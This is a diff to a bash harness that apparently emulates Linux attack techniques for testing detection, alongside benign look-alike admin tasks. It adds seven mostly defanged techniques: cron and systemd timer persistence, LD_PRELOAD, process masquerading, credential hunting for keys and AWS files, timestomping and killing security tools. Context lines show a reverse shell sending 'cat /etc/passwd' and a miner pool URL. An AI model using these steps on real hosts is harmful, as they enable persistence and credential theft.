@@ -80,7 +80,7 @@ now_ms() { date +%s%3N; }
 # builtin-only wait (no child exec): read on a pipe nobody writes to, with a timeout
 PRELUDE='_w() { local f; exec {f}<> <(:); read -r -t "$1" -u "$f" _ || true; exec {f}<&-; }'
 
-# ---- ATTACKS: 20 techniques ------------------------------------------------------------------
+# ---- ATTACKS: 27 techniques ------------------------------------------------------------------
 def reverse_shell shell 1 host_reverse_shell "bash,pty@python3,perl@perl,fifo@nc,socat@socat"
 pre_reverse_shell() { start_listener $'id\nuname -a\ncat /etc/passwd\nexit\n'; }
 body_reverse_shell() { cat <<'EOF'
@@ -126,7 +126,7 @@ if [[ $V == random ]]; then A=(-a rx/0 -o stratum+ssl://pool.supportxmr.example:
 EOF
 }
 
-def cron_persist persistence 1 host_persistence "crond,usercron,hourly"
+def cron_persist persistence 1 any "crond,usercron,hourly"
 pre_cron_persist() { trash "/etc/cron.d/$R" "/etc/cron.hourly/$R"
   [[ $V == usercron ]] && { crontab -l -u "$U" > "$BAK/usercron" 2>/dev/null || rm -f "$BAK/usercron"; }; }
 post_cron_persist() { [[ $V == usercron ]] || return 0
@@ -141,7 +141,7 @@ _w 8
 EOF
 }
 
-def systemd_persist persistence 1 host_persistence "plain,enable,timer"
+def systemd_persist persistence 1 any "plain,enable,timer"
 post_systemd_persist() { local u=sysupd-$R; systemctl disable "$u.timer" "$u.service" >/dev/null 2>&1
   rm -f /etc/systemd/system/"$u".* /etc/systemd/system/*.wants/"$u".*; systemctl daemon-reload; }
 body_systemd_persist() { cat <<'EOF'
@@ -318,7 +318,91 @@ py) python3 -c "import socket;s=socket.create_connection(('127.0.0.1',$LP));s.se
 EOF
 }
 
-# ---- BENIGN: 16 activities, several are look-alikes ---------------------------------------------
+# ---- ATTACKS added after the first blind run (7 more techniques) --------------------------------
+def timer_persist2 persistence 1 host_timer_persist "runtimer,teestart,enablenow"
+post_timer_persist2() { local u=ct-$R; systemctl disable --now "$u.timer" >/dev/null 2>&1; systemctl stop "$u.timer" "run-$u.timer" >/dev/null 2>&1
+  rm -f /etc/systemd/system/"$u".* /etc/systemd/system/*.wants/"$u".*; systemctl daemon-reload; systemctl reset-failed >/dev/null 2>&1; return 0; }
+body_timer_persist2() { cat <<'EOF'
+UN=ct-$R; Z=/etc/systemd/system
+printf '[Unit]\nDescription=Log tidy\nConditionPathExists=/nonexistent\n[Service]\nExecStart=/bin/true\n' > "/tmp/$H.svc"
+printf '[Unit]\nDescription=Log tidy timer\n[Timer]\nOnCalendar=yearly\n[Install]\nWantedBy=timers.target\n' > "/tmp/$H.tmr"
+case $V in
+runtimer) systemd-run --unit="run-$UN" --on-active=6h /bin/true >/dev/null 2>&1;;
+teestart) tee "$Z/$UN.service" < "/tmp/$H.svc" >/dev/null; tee "$Z/$UN.timer" < "/tmp/$H.tmr" >/dev/null; systemctl daemon-reload; systemctl start "$UN.timer" >/dev/null 2>&1;;
+enablenow) install -m 644 "/tmp/$H.svc" "$Z/$UN.service"; install -m 644 "/tmp/$H.tmr" "$Z/$UN.timer"; systemctl daemon-reload; systemctl enable --now "$UN.timer" >/dev/null 2>&1;; esac
+_w 6
+EOF
+}
+
+def cron_drop2 persistence 1 host_cron_drop "daily_install,weekly_cp,monthly_tee"
+pre_cron_drop2() { trash "/etc/cron.daily/$R" "/etc/cron.weekly/$R" "/etc/cron.monthly/$R"; }
+body_cron_drop2() { cat <<'EOF'
+printf '#!/bin/sh\nexit 0\n# fetch http://198.51.100.7/u\n' > "/tmp/$H.s"
+case $V in
+daily_install) install -m 755 "/tmp/$H.s" "/etc/cron.daily/$R";;
+weekly_cp) cp "/tmp/$H.s" "/etc/cron.weekly/$R"; chmod 755 "/etc/cron.weekly/$R";;
+monthly_tee) tee "/etc/cron.monthly/$R" < "/tmp/$H.s" >/dev/null; chmod 755 "/etc/cron.monthly/$R";; esac
+_w 8
+EOF
+}
+
+def ld_preload2 library_injection 1 host_ld_preload "env_ls,export_sh,preload_file"
+pre_ld_preload2() { bak /etc/ld.so.preload; }
+body_ld_preload2() { cat <<'EOF'
+L=/nonexistent/ct-$R.so   # never exists: ld.so just prints a warning and ignores it
+case $V in
+env_ls) env LD_PRELOAD="$L" ls /tmp >/dev/null 2>&1;;
+export_sh) bash -c "export LD_PRELOAD=$L; sleep 2" >/dev/null 2>&1;;
+preload_file) echo "$L" | tee /etc/ld.so.preload >/dev/null; _w 2; : > /etc/ld.so.preload;; esac
+_w 3
+EOF
+}
+
+def masquerade2 masquerade 1 host_masquerade "execa_ksoft,execa_udev,home_copy"
+pre_masquerade2() { [[ -d $UH/.cache ]] || { mkdir -p "$UH/.cache"; trash "$UH/.cache"; }; trash "$UH/.cache/kworker"; }
+body_masquerade2() { cat <<'EOF'
+case $V in
+execa_ksoft) bash -c 'exec -a "[ksoftirqd/1]" sleep 8' & p=$!;;
+execa_udev) bash -c 'exec -a /lib/systemd/systemd-udevd sleep 8' & p=$!;;
+home_copy) cp /bin/sleep "$UH/.cache/kworker"; "$UH/.cache/kworker" 8 & p=$!;; esac
+_w 4; kill "$p" 2>/dev/null; wait
+EOF
+}
+
+def cred_hunt2 credential_access 1 host_cred_hunt "grep_pass,find_keys,cat_aws,tar_gitcred"
+pre_cred_hunt2() { bak "$UH/.aws/credentials" "$UH/.git-credentials"; [[ -d $UH/.aws ]] || { mkdir -p "$UH/.aws"; trash "$UH/.aws"; }; }
+body_cred_hunt2() { cat <<'EOF'
+case $V in
+grep_pass) grep -rIsl -m1 -i 'passw' /var /opt 2>/dev/null | head -n 5 >/dev/null;;
+find_keys) find /home /root -maxdepth 4 \( -iname 'id_*' -o -iname '*.pem' -o -iname '*credentials*' \) 2>/dev/null | head -n 5 >/dev/null;;
+cat_aws) printf '[default]\naws_access_key_id=AKIALABLABLABLABLAB1\n' > "$UH/.aws/credentials"; cat "$UH/.aws/credentials" >/dev/null;;
+tar_gitcred) printf 'https://lab:lab@127.0.0.1\n' > "$UH/.git-credentials"; tar cf /dev/null "$UH/.git-credentials";; esac
+_w 2
+EOF
+}
+
+def timestomp2 defense_evasion 1 host_timestomp "touch_t,touch_ago,touch_ref"
+body_timestomp2() { cat <<'EOF'
+case $V in
+touch_t) F=/var/tmp/$H.f; : > "$F"; touch -t 201907040000 "$F";;
+touch_ago) F=/dev/shm/$H.f; : > "$F"; touch -d '3 years ago' "$F";;
+touch_ref) F=/tmp/$H.f; : > "$F"; touch -r /bin/cat "$F";; esac
+_w 2
+EOF
+}
+
+def kill_security2 defense_evasion 1 host_kill_security "pkill_decoy,killall_decoy,stop_missing"
+body_kill_security2() { cat <<'EOF'
+# only decoys started here are ever signalled; the stop_missing unit does not exist
+case $V in
+pkill_decoy) bash -c "exec -a falco-$R sleep 20" & _w 1; pkill -f "falco-$R";;
+killall_decoy) mkdir -p "/tmp/$H"; cp /bin/sleep "/tmp/$H/clamd-$R"; "/tmp/$H/clamd-$R" 20 & _w 1; killall -q "clamd-$R";;
+stop_missing) systemctl stop "auditd-$R.service" >/dev/null 2>&1; systemctl disable --now "fail2ban-$R" >/dev/null 2>&1;; esac
+_w 2; wait
+EOF
+}
+
+# ---- BENIGN: 18 activities, several are look-alikes ---------------------------------------------
 def apt_query sysadmin 0 - "apt_cache@apt-cache,dpkg_l@dpkg,dpkg_S@dpkg,apt_list@apt"
 body_apt_query() { cat <<'EOF'
 {
@@ -503,6 +587,30 @@ case $V in
 cron_list) crontab -l -u "$U"; cat /etc/crontab; ls -l /etc/cron.d /etc/cron.hourly;;
 timers) systemctl list-timers --no-pager; systemctl list-unit-files --type=timer --no-pager;;
 journal_cron) journalctl -u cron -n 20 --no-pager;; esac
+} >/dev/null 2>&1
+_w 3
+EOF
+}
+
+def admin_touch sysadmin 0 - "touch_new,touch_now,touch_c"
+body_admin_touch() { cat <<'EOF'
+F=/var/tmp/$H.t
+case $V in
+touch_new) touch "$F"; ls -l "$F" >/dev/null;;
+touch_now) : > "$F"; touch -d now "$F";;
+touch_c) touch -c "$F" /var/tmp/$H.none;; esac
+_w 2
+EOF
+}
+
+def sec_status_search lookalike 0 - "status@systemctl,pgrep,grep_proj,timers@systemctl"
+body_sec_status_search() { cat <<'EOF'
+{
+case $V in
+status) systemctl is-active rsyslog; systemctl is-enabled ufw; systemctl status cron --no-pager;;
+pgrep) pgrep -a sshd; pgrep -l rsyslogd;;
+grep_proj) mkdir -p "/var/tmp/$H-p/src"; printf 'token = os.environ["T"]\npassword_field = 1\n' > "/var/tmp/$H-p/src/a.py"; grep -rn 'token\|password' "/var/tmp/$H-p/src"; find "/var/tmp/$H-p" -name '*.py';;
+timers) systemctl list-timers --no-pager;; esac
 } >/dev/null 2>&1
 _w 3
 EOF
